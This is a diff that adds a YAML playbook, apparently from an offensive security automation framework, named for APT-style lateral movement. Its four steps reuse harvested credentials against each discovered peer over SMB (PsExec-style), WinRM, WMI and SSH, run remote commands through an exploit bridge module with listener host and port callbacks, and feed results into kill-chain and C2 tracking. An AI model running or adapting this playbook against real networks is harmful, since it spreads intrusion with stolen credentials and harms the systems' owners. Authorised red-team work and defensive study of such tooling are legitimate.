@@ -1,0 +1,84 @@
+name: apt_lateral_movement
+version: 2
+description: 'Operator-side lateral movement: reuse harvested credentials over SMB, WinRM, WMI and SSH, proving remote execution per transport. Run per discovered peer, optionally through a proxychains pivot.'
+enabled: true
+tags:
+- apt
+- ad
+- lateral
+- pivot
+- smb
+- winrm
+- wmi
+- ssh
+- credentials
+- windows
+- linux
+platforms:
+- windows
+- linux
+total_timeout: 900
+defaults:
+  lhost: 127.0.0.1
+  lport: '4444'
+steps:
+- id: smb
+  phase: lateral
+  description: Validate credentials over SMB and run a command (PsExec-style).
+  run: python3 modules/atomic_exploit_bridge.py run --id win_lateral_smbexec --rhost
+    {target} --lhost {lhost} --lport {lport} --port 445 --feed
+  timeout: 120
+  continue_on_error: true
+  sinks:
+  - world_model
+  - killchain
+  - intel_graph
+  - attack_graph
+  - c2_surfaces
+  - objectives
+  - report
+- id: winrm
+  phase: lateral
+  description: Validate credentials over WinRM and run a command.
+  run: python3 modules/atomic_exploit_bridge.py run --id win_lateral_winrm --rhost
+    {target} --lhost {lhost} --lport {lport} --port 5985 --feed
+  timeout: 120
+  continue_on_error: true
+  sinks:
+  - world_model
+  - killchain
+  - intel_graph
+  - attack_graph
+  - c2_surfaces
+  - objectives
+  - report
+- id: wmi
+  phase: lateral
+  description: Create a remote process over WMI without a service binary.
+  run: python3 modules/atomic_exploit_bridge.py run --id win_lateral_wmiexec --rhost
+    {target} --lhost {lhost} --lport {lport} --port 445 --feed
+  timeout: 120
+  continue_on_error: true
+  sinks:
+  - world_model
+  - killchain
+  - intel_graph
+  - attack_graph
+  - c2_surfaces
+  - objectives
+  - report
+- id: ssh
+  phase: lateral
+  description: Validate Linux credentials over SSH and run a command.
+  run: python3 modules/atomic_exploit_bridge.py run --id lin_lateral_ssh --rhost
+    {target} --lhost {lhost} --lport {lport} --port 22 --feed
+  timeout: 120
+  continue_on_error: true
+  sinks:
+  - world_model
+  - killchain
+  - intel_graph
+  - attack_graph
+  - c2_surfaces
+  - objectives
+  - report
